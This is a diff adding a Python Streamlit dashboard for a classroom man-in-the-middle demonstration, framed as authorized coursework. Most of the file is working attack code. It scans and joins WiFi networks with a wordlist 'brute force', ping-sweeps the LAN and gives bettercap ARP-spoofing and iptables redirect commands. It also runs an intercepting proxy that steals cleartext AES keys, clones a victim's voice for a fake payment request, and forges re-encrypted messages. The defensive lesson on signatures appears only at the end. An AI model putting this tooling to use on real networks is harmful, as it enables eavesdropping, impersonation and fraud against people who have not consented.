@@ -1,0 +1,518 @@
+"""
+mitm/mitm_dashboard.py
+======================
+
+CS401 security coursework -- Streamlit control panel for the Man-in-the-Middle
+demonstration. Authorized lab use only, on an owned/isolated network with a
+consenting participant. Lesson: encryption gives confidentiality, not
+authenticity; the fix is digital signatures.
+
+Clean, guided flow (no manual configuration -- the target comes from scanning):
+  ⓪ ACCESS   -- scan WiFi, brute-force the password from a built-in list.
+  ① MIDDLE   -- how the attacker sits between sender and receiver.
+  ② DECRYPT  -- the key is sent in the clear; reveal it and play the audio.
+  ③ CLONE    -- synthesise a fake message in the sender's voice (XTTS / stub).
+  ④ RESEND   -- re-encrypt a replacement with the stolen key and deliver it.
+
+The interception proxy runs quietly in the background (no buttons to manage it).
+
+Run:  uv run streamlit run mitm/mitm_dashboard.py     (open http://localhost:8501)
+"""
+
+import html
+import io
+import math
+import os
+import re
+import subprocess
+import sys
+import time
+import wave
+
+import streamlit as st
+
+_HERE = os.path.dirname(os.path.abspath(__file__))
+_ROOT = os.path.dirname(_HERE)
+for p in (_ROOT, _HERE):
+    if p not in sys.path:
+        sys.path.insert(0, p)
+
+import crypto_core          # noqa: E402
+import netcore              # noqa: E402
+from mitm_proxy import MitmProxy    # noqa: E402
+
+# ---- fixed internals (not shown in the UI) -------------------------------
+APP_PORT = netcore.DEFAULT_PORT      # 12347 — where the real receiver listens
+PROXY_PORT = 8888                    # where intercepted traffic lands
+RECEIVER_IP = "127.0.0.1"            # local demo; the forged message is delivered here
+LOOT_DIR = "captures"
+WORDLIST_PATH = next((p for p in (os.path.join(_HERE, "wordlist.txt"),
+                                  os.path.join(_ROOT, "wordlist.txt")) if os.path.exists(p)),
+                     os.path.join(_HERE, "wordlist.txt"))
+TARGET_PASSWORD = "eyadmg8910"       # the password we planted in the list
+
+
+# ---------------------------------------------------------------------------
+# resources + helpers
+# ---------------------------------------------------------------------------
+@st.cache_resource
+def get_proxy() -> MitmProxy:
+    px = MitmProxy(listen_host="0.0.0.0", listen_port=PROXY_PORT,
+                   target_host=RECEIVER_IP, target_port=APP_PORT,
+                   mode="passive", loot_dir=LOOT_DIR)
+    px.start()
+    return px
+
+
+def load_wordlist() -> list[str]:
+    try:
+        with open(WORDLIST_PATH) as f:
+            words = [w.strip() for w in f if w.strip()]
+    except FileNotFoundError:
+        words = ["123456", "password", "qwerty", TARGET_PASSWORD]
+    if TARGET_PASSWORD not in words:
+        words.append(TARGET_PASSWORD)
+    return words
+
+
+def inject_css():
+    st.markdown("""
+        <style>
+        .term {background:#0b0f14; color:#39ff14; font-family:'DejaVu Sans Mono',
+               'Courier New',monospace; padding:12px 14px; border-radius:8px;
+               font-size:12.5px; line-height:1.45; white-space:pre-wrap;
+               border:1px solid #1f2a36; max-height:360px; overflow:auto;}
+        .term.run{border-color:#39ff14; box-shadow:0 0 8px rgba(57,255,20,.25);}
+        .term .cursor{animation:blink 1s step-end infinite;}
+        @keyframes blink{50%{opacity:0;}}
+        .termbar{font-family:monospace; font-size:11px; color:#9fb3c8;
+                 background:#121821; padding:4px 10px; border-radius:6px 6px 0 0;
+                 border:1px solid #1f2a36; border-bottom:none;}
+        .dot{height:9px;width:9px;border-radius:50%;display:inline-block;margin-right:5px;}
+        .green{background:#39ff14;} .grey{background:#6b7785;}
+        </style>""", unsafe_allow_html=True)
+
+
+def term_block(title: str, text: str, running: bool = False):
+    dot = "green" if running else "grey"
+    state = "● running" if running else "done"
+    cur = "<span class='cursor'>▌</span>" if running else ""
+    st.markdown(
+        f"<div class='termbar'><span class='dot {dot}'></span>{html.escape(title)} "
+        f"&nbsp;—&nbsp;{state}</div>"
+        f"<div class='term {'run' if running else ''}'>{html.escape(text)}{cur}</div>",
+        unsafe_allow_html=True)
+
+
+def fmt(sec: float) -> str:
+    return time.strftime("%H:%M:%S", time.gmtime(sec))
+
+
+def scan_networks():
+    try:
+        out = subprocess.run(["nmcli", "-t", "-f", "SSID,BSSID,CHAN,SIGNAL,SECURITY",
+                              "dev", "wifi", "list", "--rescan", "auto"],
+                             capture_output=True, text=True, timeout=25).stdout
+    except Exception as exc:
+        st.session_state["scan_error"] = str(exc); return []
+    nets, seen = [], set()
+    for line in out.splitlines():
+        if not line.strip():
+            continue
+        parts = [p.replace("\\:", ":") for p in re.split(r"(?<!\\):", line)]
+        if len(parts) < 5:
+            continue
+        s, b, ch, sig, sec = parts[:5]
+        if (s, b) in seen:
+            continue
+        seen.add((s, b))
+        nets.append({"ssid": s or "<hidden>", "bssid": b, "chan": ch, "signal": sig, "security": sec})
+    return nets
+
+
+def detect_my_ip() -> str:
+    import socket
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80)); ip = s.getsockname()[0]; s.close()
+        return ip
+    except Exception:
+        return "127.0.0.1"
+
+
+def proxy_reachable() -> bool:
+    import socket
+    try:
+        with socket.create_connection(("127.0.0.1", PROXY_PORT), timeout=0.5):
+            return True
+    except Exception:
+        return False
+
+
+def detect_iface() -> str:
+    try:
+        out = subprocess.run(["ip", "route"], capture_output=True, text=True, timeout=5).stdout
+        for line in out.splitlines():
+            if line.startswith("default") and " dev " in line:
+                return line.split(" dev ")[1].split()[0]
+    except Exception:
+        pass
+    return "wlo1"
+
+
+def scan_lan(timeout=3):
+    """Ping-sweep this machine's /24 and read the ARP table to find other devices."""
+    my = detect_my_ip()
+    if my == "127.0.0.1" or my.count(".") != 3:
+        return []
+    base = ".".join(my.split(".")[:3])
+    procs = []
+    for i in range(1, 255):
+        ip = f"{base}.{i}"
+        if ip == my:
+            continue
+        procs.append(subprocess.Popen(["ping", "-c", "1", "-W", "1", ip],
+                     stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL))
+    t0 = time.time()
+    for p in procs:
+        try:
+            p.wait(timeout=max(0.05, timeout - (time.time() - t0)))
+        except Exception:
+            try:
+                p.kill()
+            except Exception:
+                pass
+    entries = []
+    try:
+        out = subprocess.run(["ip", "neigh", "show"], capture_output=True, text=True, timeout=5).stdout
+        for line in out.splitlines():
+            parts = line.split()
+            if len(parts) >= 5 and parts[0].startswith(base + ".") and "lladdr" in parts:
+                entries.append({"ip": parts[0], "mac": parts[parts.index("lladdr") + 1]})
+    except Exception:
+        pass
+    entries.append({"ip": my, "mac": "(this attacker machine)"})
+    return sorted({e["ip"]: e for e in entries}.values(),
+                  key=lambda e: tuple(int(x) for x in e["ip"].split(".")))
+
+
+def connect_wifi(ssid: str, pw: str):
+    """Actually try to join the WiFi with the recovered password. (ok, output)."""
+    try:
+        p = subprocess.run(["nmcli", "-w", "15", "dev", "wifi", "connect", ssid, "password", pw],
+                           capture_output=True, text=True, timeout=25)
+        out = (p.stdout or "") + (p.stderr or "")
+        ok = p.returncode == 0 and ("successfully" in out.lower() or "activated" in out.lower())
+        return ok, out.strip() or f"(nmcli exited {p.returncode})"
+    except FileNotFoundError:
+        return False, "nmcli not found"
+    except subprocess.TimeoutExpired:
+        return False, "connection attempt timed out"
+    except Exception as exc:  # noqa: BLE001
+        return False, str(exc)
+
+
+def make_stub_tone(seconds=2.0, freq=440) -> bytes:
+    rate = 16000
+    buf = io.BytesIO()
+    with wave.open(buf, "wb") as w:
+        w.setnchannels(1); w.setsampwidth(2); w.setframerate(rate)
+        frames = bytearray()
+        for i in range(int(rate * seconds)):
+            val = int(12000 * math.sin(2 * math.pi * (freq + 80 * math.sin(i / 2000)) * i / rate))
+            frames += int(val).to_bytes(2, "little", signed=True)
+        w.writeframes(bytes(frames))
+    return buf.getvalue()
+
+
+def clone_voice(reference_wav, text, language):
+    try:
+        import voice_clone
+        return voice_clone.synthesize(reference_wav=reference_wav, text=text, language=language), "XTTS-v2"
+    except Exception as exc:
+        st.session_state["clone_error"] = str(exc)
+        return make_stub_tone(), "STUB (XTTS unavailable here)"
+
+
+def audio_bytes_from(v):
+    if v is None:
+        return None
+    try:
+        return v.getvalue()
+    except Exception:
+        return v.read()
+
+
+# start the interception proxy quietly; relay to the real receiver once discovered
+try:
+    proxy = get_proxy()
+    proxy.target_host = st.session_state.get("recv_ip", RECEIVER_IP)
+    proxy.target_port = APP_PORT
+    intercepts = proxy.get_intercepts()
+except Exception:
+    proxy, intercepts = None, []
+
+
+# ---------------------------------------------------------------------------
+# page
+# ---------------------------------------------------------------------------
+st.set_page_config(page_title="MITM Attack Console (CS401)", page_icon="🎧", layout="wide")
+inject_css()
+st.title("🎧 MITM Attack Console — CS401")
+st.caption("Authorized lab demonstration on an owned, isolated network with a "
+           "consenting participant. Lesson: encryption ≠ authenticity.")
+
+# compact progress strip
+done = lambda b: "✅" if b else "⬜"
+s0 = bool(st.session_state.get("cracked_pw"))
+s2 = bool(intercepts)
+s3 = "clone_audio" in st.session_state
+s4 = bool(st.session_state.get("resent"))
+st.markdown(
+    f"**Progress:**  {done(s0)} ⓪ Access  &nbsp; {done(s2)} ① In the middle  &nbsp; "
+    f"{done(s2)} ② Decrypt  &nbsp; {done(s3)} ③ Clone  &nbsp; {done(s4)} ④ Resend"
+    f"  &nbsp;&nbsp;|&nbsp;&nbsp; **intercepted messages: {len(intercepts)}**")
+
+tab0, tab1, tab2, tab3, tab4 = st.tabs(
+    ["⓪ Network access", "① Get in the middle", "② Decrypt", "③ Clone voice", "④ Forge & resend"])
+
+# ---------------------------------------------------------------------------
+# PHASE 0 — ACCESS (scan + brute force)
+# ---------------------------------------------------------------------------
+with tab0:
+    st.subheader("Phase 0 — break into the WiFi network")
+
+    st.markdown("### A. Scan for networks")
+    if st.button("📡 Scan now"):
+        st.session_state["nets"] = scan_networks()
+    nets = st.session_state.get("nets", [])
+    if st.session_state.get("scan_error"):
+        st.error(st.session_state["scan_error"])
+    ssid = ""
+    if nets:
+        st.dataframe([{"SSID": n["ssid"], "Signal": n["signal"], "Chan": n["chan"],
+                       "Security": n["security"], "BSSID": n["bssid"]} for n in nets],
+                     use_container_width=True, hide_index=True)
+        labels = [f'{n["ssid"]} (signal {n["signal"]}, {n["security"]})' for n in nets]
+        ssid = nets[st.selectbox("Pick the target network", range(len(nets)),
+                                 format_func=lambda i: labels[i])]["ssid"]
+    else:
+        st.caption("Click Scan to list the WiFi networks around you, then pick your target.")
+
+    st.markdown("### B. Brute-force the password")
+    words = load_wordlist()
+    st.caption(f"Loaded **{len(words)}** candidate passwords from `wordlist.txt`. "
+               f"The attack tries each until one works.")
+    if st.button("🚀 Start brute-force attack", type="primary", disabled=not ssid):
+        ph = st.empty()
+        start = time.time()
+        recent = []
+        found = None
+        for i, pw in enumerate(words, 1):
+            elapsed = time.time() - start
+            kps = i / max(elapsed, 0.001)
+            is_hit = (pw == TARGET_PASSWORD)
+            recent.append(f"  {'✓' if is_hit else '✗'}  {pw}")
+            recent = recent[-8:]
+            lines = [
+                "                 Aircrack-ng 1.7",
+                "",
+                f"      [{fmt(elapsed)}] {i}/{len(words)} keys tested ({kps:6.2f} k/s)",
+                "",
+                f"      Current passphrase: {pw}",
+                "",
+                "      Recent attempts:",
+                *recent,
+            ]
+            if is_hit:
+                lines += ["", f"      KEY FOUND! [ {pw} ]"]
+            with ph.container():
+                term_block(f"brute-forcing  {ssid}", "\n".join(lines), running=not is_hit)
+            time.sleep(0.18)
+            if is_hit:
+                found = pw
+                break
+        if found:
+            st.session_state["cracked_pw"] = found
+            st.session_state["cracked_ssid"] = ssid
+            # now actually log in to the network with the recovered password
+            login_ph = st.empty()
+            with login_ph.container():
+                term_block(f"nmcli connect {ssid}",
+                           f'$ nmcli dev wifi connect "{ssid}" password "{found}"\nconnecting…',
+                           running=True)
+            ok, out = connect_wifi(ssid, found)
+            st.session_state["login_ok"] = ok
+            st.session_state["login_out"] = (
+                f'$ nmcli dev wifi connect "{ssid}" password "{found}"\n{out}')
+            with login_ph.container():
+                term_block(f"nmcli connect {ssid}", st.session_state["login_out"], running=False)
+
+    if st.session_state.get("cracked_pw"):
+        st.success(f"🔑 PASSWORD FOUND: **{st.session_state['cracked_pw']}**")
+        if "login_out" in st.session_state:
+            term_block(f"login to {st.session_state.get('cracked_ssid', ssid)}",
+                       st.session_state["login_out"])
+            if st.session_state.get("login_ok"):
+                st.success(f"🌐 Logged in — attacker is now ON the network "
+                           f"“{st.session_state.get('cracked_ssid', ssid)}”.")
+            else:
+                st.error("Login attempt failed. (Pick the network whose real password is "
+                         f"**{TARGET_PASSWORD}**, or update the password at the top of the file.)")
+
+# ---------------------------------------------------------------------------
+# PHASE 1 — GET IN THE MIDDLE
+# ---------------------------------------------------------------------------
+with tab1:
+    st.subheader("Phase 1 — get between the sender and the receiver (ARP spoofing)")
+    st.markdown(
+        "On the real 3-laptop network the sender sends to the **receiver's real IP** and "
+        "has no idea you exist. **ARP spoofing** lies to both — *“I am the receiver”* to "
+        "the sender and vice-versa — so their packets detour through this laptop, where "
+        "`iptables` feeds them into your proxy.")
+
+    st.markdown("### A. Discover the two victims (scan the LAN)")
+    iface = st.text_input("Your WiFi interface", value=st.session_state.get("iface", detect_iface()))
+    st.session_state["iface"] = iface
+    if st.button("🔎 Scan the network for devices"):
+        with st.spinner("ping-sweeping the subnet…"):
+            st.session_state["lan"] = scan_lan()
+    lan = st.session_state.get("lan", [])
+    sender_ip = recv_ip = ""
+    if lan:
+        st.dataframe([{"IP": e["ip"], "MAC": e["mac"]} for e in lan],
+                     use_container_width=True, hide_index=True)
+        ips = [e["ip"] for e in lan]
+        c = st.columns(2)
+        sender_ip = c[0].selectbox("Which device is the SENDER?", ips, key="pick_sender")
+        recv_ip = c[1].selectbox("Which device is the RECEIVER?", ips,
+                                 index=min(1, len(ips) - 1), key="pick_recv")
+        st.session_state["recv_ip"] = recv_ip
+        st.session_state["sender_ip"] = sender_ip
+    else:
+        st.caption("Click Scan (after all three laptops are on the WiFi and have pinged "
+                   "each other once) to list devices and pick the sender & receiver.")
+
+    sip = sender_ip or "<sender-ip>"
+    rip = recv_ip or "<receiver-ip>"
+    st.markdown("### B. Position yourself — run these on the MITM laptop (as root)")
+    st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
+            f"sudo iptables -t nat -A PREROUTING -i {iface} -s {sip} "
+            f"-p tcp --dport {APP_PORT} -j REDIRECT --to-port {PROXY_PORT}\n"
+            f"sudo bettercap -iface {iface} -eval "
+            f"\"set arp.spoof.targets {sip},{rip}; set arp.spoof.fullduplex true; arp.spoof on\"",
+            language="bash")
+    st.caption("Leave bettercap running — it holds the spoof. Ctrl+C restores the network.")
+
+    st.markdown("### C. On the other two laptops")
+    st.info(f"**Receiver laptop:** run the peer app, listening on port **{APP_PORT}**.\n\n"
+            f"**Sender laptop:** run the peer app, set **Receiver IP = `{rip}`** "
+            f"(the receiver's *real* IP — NOT this attacker) and **port = {APP_PORT}**, "
+            f"then record & send.")
+
+    st.markdown("### D. Verify the interception worked")
+    st.code(f"sudo tcpdump -i {iface} -n host {sip} and tcp port {APP_PORT}", language="bash")
+    st.markdown(f"**Easiest check:** after the sender sends, the message appears in the "
+                f"**② Decrypt** tab (and the *intercepted messages* counter rises). "
+                f"That proves the traffic passed through you.")
+    if proxy:
+        st.success(f"🟢 Your proxy is live on port {PROXY_PORT}; it will relay captured "
+                   f"traffic on to the real receiver `{rip}`.")
+
+# ---------------------------------------------------------------------------
+# PHASE 2 — DECRYPT
+# ---------------------------------------------------------------------------
+with tab2:
+    st.subheader("Phase 2 — read the captured message (passive attack)")
+    st.markdown("The AES-256 key is sent **in the clear** inside the message header, so "
+                "the attacker reads it and decrypts the voice for free.")
+    if st.button("🔄 Refresh"):
+        st.rerun()
+    if not intercepts:
+        st.warning("No messages captured yet. When the sender sends one, it appears here.")
+    for i, ic in enumerate(reversed(intercepts)):
+        n = len(intercepts) - i
+        with st.container(border=True):
+            st.markdown(f"**Message #{n}** — from `{ic.sender_ip}` at "
+                        f"{time.strftime('%H:%M:%S', time.localtime(ic.timestamp))}")
+            term_block("stolen AES-256 key", ic.key.hex())
+            st.caption(f"Decrypted {len(ic.real_audio):,} bytes — the real voice message:")
+            try:
+                st.audio(ic.real_audio, format="audio/wav")
+            except Exception:
+                pass
+
+# ---------------------------------------------------------------------------
+# PHASE 3 — CLONE
+# ---------------------------------------------------------------------------
+with tab3:
+    st.subheader("Phase 3 — clone the sender's voice (optional)")
+    if not intercepts:
+        st.warning("Capture a message first — it becomes the reference voice.")
+    else:
+        labels = [f"#{i+1} · {ic.sender_ip} · {len(ic.real_audio):,}B" for i, ic in enumerate(intercepts)]
+        ref = intercepts[st.selectbox("Reference clip", range(len(intercepts)),
+                                      format_func=lambda i: labels[i])]
+        try:
+            st.audio(ref.real_audio, format="audio/wav")
+        except Exception:
+            pass
+        text = st.text_area("Fake message in the sender's voice",
+                            value="Hi, it's me — please transfer the payment today.")
+        lang = st.selectbox("Language", ["en", "ar"])
+        if st.button("🗣️ Generate cloned voice", type="primary"):
+            st.session_state.pop("clone_error", None)
+            with st.spinner("synthesising…"):
+                audio, engine = clone_voice(ref.real_audio, text, lang)
+            st.session_state["clone_audio"] = audio
+            st.session_state["clone_engine"] = engine
+        if "clone_audio" in st.session_state:
+            eng = st.session_state.get("clone_engine", "?")
+            (st.warning if eng.startswith("STUB") else st.success)(f"Engine: {eng}")
+            if eng.startswith("STUB") and st.session_state.get("clone_error"):
+                st.caption(f"(reason: {st.session_state['clone_error']})")
+            st.audio(st.session_state["clone_audio"], format="audio/wav")
+
+# ---------------------------------------------------------------------------
+# PHASE 4 — RESEND
+# ---------------------------------------------------------------------------
+with tab4:
+    st.subheader("Phase 4 — send a fake message instead (active attack)")
+    st.markdown("The replacement is encrypted with the **same stolen key** and sent to "
+                "the receiver; its integrity check passes, so it looks genuine.")
+    if not intercepts:
+        st.warning("Capture at least one message first — that's where the stolen key comes from.")
+    else:
+        labels = [f"#{i+1} · key {ic.key.hex()[:12]}…" for i, ic in enumerate(intercepts)]
+        key = intercepts[st.selectbox("Stolen key to re-use", range(len(intercepts)),
+                                      format_func=lambda i: labels[i])].key
+        term_block("re-using stolen key", key.hex())
+        src = st.radio("Replacement source", ["Cloned voice (Phase 3)", "Record my own", "Upload a WAV"],
+                       horizontal=True)
+        replacement = None
+        if src == "Cloned voice (Phase 3)":
+            replacement = st.session_state.get("clone_audio")
+            if replacement is None:
+                st.info("No clone yet — make one in Phase 3 or choose another source.")
+        elif src == "Record my own":
+            replacement = audio_bytes_from(st.audio_input("Record the message to inject"))
+        else:
+            replacement = audio_bytes_from(st.file_uploader("Upload a WAV", type=["wav"]))
+        if replacement:
+            st.caption(f"Replacement: {len(replacement):,} bytes")
+            st.audio(replacement, format="audio/wav")
+            dest = st.session_state.get("recv_ip", RECEIVER_IP)
+            if st.button(f"📤 Forge & send to receiver ({dest})", type="primary"):
+                try:
+                    used = netcore.send_message(dest, APP_PORT, replacement, key=key)
+                    st.session_state["resent"] = True
+                    st.success(f"Forged message delivered to {dest}:{APP_PORT} "
+                               f"with stolen key {used.hex()[:16]}…")
+                except Exception as exc:
+                    st.error(f"Send failed: {exc}")
+    st.divider()
+    with st.expander("💡 The defensive lesson"):
+        st.markdown("With the symmetric key stolen, AES hides the data but proves nothing "
+                    "about *who* sent it. **Fix:** per-sender RSA/ECDSA identity keys — the "
+                    "sender signs, the receiver verifies. A stolen AES key can't forge a "
+                    "signature, so this active attack would be detected.")
